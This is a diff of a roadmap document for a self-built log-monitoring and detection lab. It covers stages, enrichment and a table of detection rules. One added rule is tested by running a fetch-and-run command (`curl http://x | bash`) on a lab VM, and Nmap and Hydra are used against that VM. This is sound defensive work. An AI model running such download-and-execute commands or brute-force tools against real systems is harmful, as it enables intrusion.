@@ -6,18 +6,20 @@ How to run and verify finished stages: [README.md](../README.md).
 
 ## Overview
 
-| # | Stage | Main pieces | Status |
-|---|---|---|---|
-| 0 | Setup | Docker Engine + Compose v2, Git repo, `vm.max_map_count` | ✅ done |
-| 1 | Storage | OpenSearch 3.8.0 + OpenSearch Dashboards 3.8.0 | ✅ done |
-| 2 | Ingestion | Fluent Bit 5.1.3 container shipping host logs | ✅ done |
-| 3 | Parsing | Fluent Bit parser + Lua normalizer + OpenSearch index template | ✅ done |
-| 4 | Lab | KVM Ubuntu Server VM, SSH, UFW logging, forwarding | ✅ done |
-| 5 | Detection | Python detector (threshold/sequence/match), rules R001–R007, `alerts` index | ✅ done |
-| 6 | Enrichment (optional) | GeoIP (DB-IP Lite), IP blocklist, rule R008 | ⬜ next |
-| 7 | Dashboard | FastAPI API + static HTML/JS + Chart.js | ✅ done |
-| 8 | Notifications + triage | Telegram or email alerts, acknowledge/close | ⬜ next |
-| 9 | Demo + docs | One-command attack demo, README, architecture notes | ⬜ |
+| #   | Stage                  | Main pieces                               | Status  |
+| --- | ---------------------- | ----------------------------------------- | ------- |
+| 0   | Setup                  | Docker + Compose, Git, `vm.max_map_count` | ✅ done |
+| 1   | Storage                | OpenSearch + Dashboards 3.8.0             | ✅ done |
+| 2   | Ingestion              | Fluent Bit 5.1.3 shipping host logs       | ✅ done |
+| 3   | Parsing                | Parsers, Lua normalizer, index template   | ✅ done |
+| 4   | Lab                    | KVM Ubuntu VM, SSH, UFW, forwarding       | ✅ done |
+| 5   | Detection              | Python detector, rules R001–R010, ATT&CK  | ✅ done |
+| 6   | Enrichment             | GeoIP, threat-intel blocklist, R010       | ✅ done |
+| 7   | Dashboard              | SOC console: incidents, ATT&CK, metrics   | ✅ done |
+| 8   | Notifications + triage | triage done; Telegram/email next          | ⬜ next |
+| 9   | Demo + docs            | Attack demo script, README                | ✅ done |
+| +   | Correlation            | Alerts grouped into incidents             | ✅ done |
+| +   | Security               | TLS, service accounts, login, audit log   | ✅ done |
 
 ```
 Log sources (Pop!_OS host + Ubuntu Server VM)
@@ -45,7 +47,7 @@ Fluent Bit  ──►  OpenSearch  ◄──  Detection engine (Python)
 - **Goal:** somewhere to store and search events.
 - **Built:** `docker-compose.yml` with OpenSearch (single node, 1 GiB heap from `.env`)
   and OpenSearch Dashboards. Both bound to `127.0.0.1`; security plugin disabled (dev only).
-- **Done when:** `curl localhost:9200` returns cluster info; Dashboards opens at
+- **Done when:** `./scripts/oscurl /` returns cluster info; Dashboards opens at
   `localhost:5601`.
 
 ### Stage 2 — Ingestion ✅
@@ -77,7 +79,7 @@ Fluent Bit  ──►  OpenSearch  ◄──  Detection engine (Python)
 - **Done when:** Nmap/Hydra from the host against the VM creates parsed events.
 - **Attack tools only ever target this lab VM.**
 
-### Stage 5 — Detection ✅ next
+### Stage 5 — Detection ✅
 
 - **Goal:** raise alerts automatically.
 - **Built:** `detector/` Python service (Docker container). One YAML rule per file in
@@ -86,11 +88,12 @@ Fluent Bit  ──►  OpenSearch  ◄──  Detection engine (Python)
   writes to the `alerts` index. Rules R001–R007 (see below).
 - **Done when:** brute-force and port-scan attempts create alerts automatically.
 
-### Stage 6 — Enrichment (optional) ⬜ next
+### Stage 6 — Enrichment ✅
 
 - **Goal:** add context to events.
-- **Built:** GeoIP lookup from the free DB-IP Lite database (`source.geo.country`),
-  a free IP blocklist (`threat.matched`), and rule R008.
+- **Built:** GeoIP lookup from the free DB-IP Lite database (`source.geo.country_name`),
+  the FireHOL level1 blocklist plus a local list (`threat.intel.*`), and rule R010.
+  Done in the detector on alerts ([detector/intel.py](../detector/intel.py)).
 - **Done when:** events show a country; blocklisted IPs are flagged.
 
 ### Stage 7 — Dashboard ✅
@@ -119,18 +122,18 @@ Fluent Bit  ──►  OpenSearch  ◄──  Detection engine (Python)
 
 ## Detection rules
 
-| ID | Rule | Logic | Severity | Stage |
-|---|---|---|---|---|
-| R001 | SSH brute force | ≥10 failed SSH logins from one IP in 2 min | high | 5 |
-| R002 | Brute force then success | R001 condition, then a success from the same IP within 10 min | critical | 5 |
-| R003 | Port scan | ≥20 distinct destination ports blocked from one IP in 1 min (UFW) | medium | 5 |
-| R004 | New user created | any `user_created` event | medium | 5 |
-| R005 | User added to sudo group | sudo/admin group change | high | 5 |
-| R006 | Root login via SSH | successful SSH login as `root` | high | 5 |
-| R007 | Off-hours login | successful login outside configurable hours | low | 5 |
-| R008 | Suspicious URL requested | web request to a sensitive path / scan pattern (nginx) | medium | + |
-| R009 | Download-and-execute (ClickFix) | shell command piping a download into a shell | high | + |
-| (R008 orig) | Known-bad IP | `source.ip` in threat-intel blocklist | high | 6 (skipped) |
+| ID   | Rule                       | Logic                                       | Severity | Stage |
+| ---- | -------------------------- | ------------------------------------------- | -------- | ----- |
+| R001 | SSH brute force            | ≥10 failed SSH logins from one IP in 2 min  | high     | 5     |
+| R002 | Brute force then success   | R001, then a success from same IP in 10 min | critical | 5     |
+| R003 | Port scan                  | ≥20 blocked ports from one IP in 1 min      | medium   | 5     |
+| R004 | New user created           | any `user_created` event                    | medium   | 5     |
+| R005 | User added to sudo         | sudo/admin group change                     | high     | 5     |
+| R006 | Root login via SSH         | successful SSH login as `root`              | high     | 5     |
+| R007 | Off-hours login            | login outside business hours                | low      | 5     |
+| R008 | Suspicious URL requested   | request to sensitive path (nginx)           | medium   | extra |
+| R009 | ClickFix download-and-exec | download piped into a shell                 | high     | extra |
+| R010 | Traffic from known-bad IP  | source IP on threat-intel blocklist         | high     | 6     |
 
 ## Added rules (beyond the base set)
 
@@ -146,8 +149,8 @@ log source on the lab VM:
   run `curl http://x | bash` on the VM.
 
 The detector's `match` engine gained wildcard/regex support (`any_wildcard`,
-`any_regexp`) to drive these. The original spec's R008 (known-bad IP) was part of
-the optional Stage 6, which was skipped.
+`any_regexp`) to drive these. The original spec's known-bad-IP rule became R010
+when Stage 6 (enrichment) was built.
 
 ## Notes and risks
 
